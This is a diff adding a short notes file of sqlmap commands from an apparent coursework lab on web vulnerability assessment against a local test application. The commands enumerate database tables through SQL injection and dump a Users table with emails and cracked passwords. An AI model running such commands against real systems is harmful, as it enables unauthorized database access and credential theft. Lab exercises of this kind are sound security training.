@@ -1,0 +1,19 @@
+# SQLMap commands used in Exp 4 (Web Application Vulnerability Assessment)
+
+# 1. Install (no sudo - git clone to home)
+git clone --depth 1 https://github.com/sqlmapproject/sqlmap.git /home/arpit/sqlmap
+
+# 2. Detection + schema enumeration (22 tables extracted)
+python3 /home/arpit/sqlmap/sqlmap.py -u "http://localhost:3000/rest/products/search?q=apple" \
+  -p q --dbms=SQLite --batch --level=3 --risk=3 --tables \
+  --output-dir=/home/arpit/cns/exp4/sqlmap
+
+# 3. Dump Users table (id,email,password,role) with cracked passwords
+python3 /home/arpit/sqlmap/sqlmap.py -u "http://localhost:3000/rest/products/search?q=apple" \
+  -p q --dbms=SQLite --batch --technique=E --dump -T Users -C id,email,password,role \
+  --output-dir=/home/arpit/cns/exp4/sqlmap
+
+# Outputs:
+#   /home/arpit/cns/exp4/sqlmap/localhost/            - session data
+#   /home/arpit/cns/exp4/sqlmap/sqlmap_dump_users.log - full console output of Users dump
+#   /home/arpit/cns/exp4/sqlmap/localhost/dump/SQLite_masterdb/Users.csv - extracted credentials
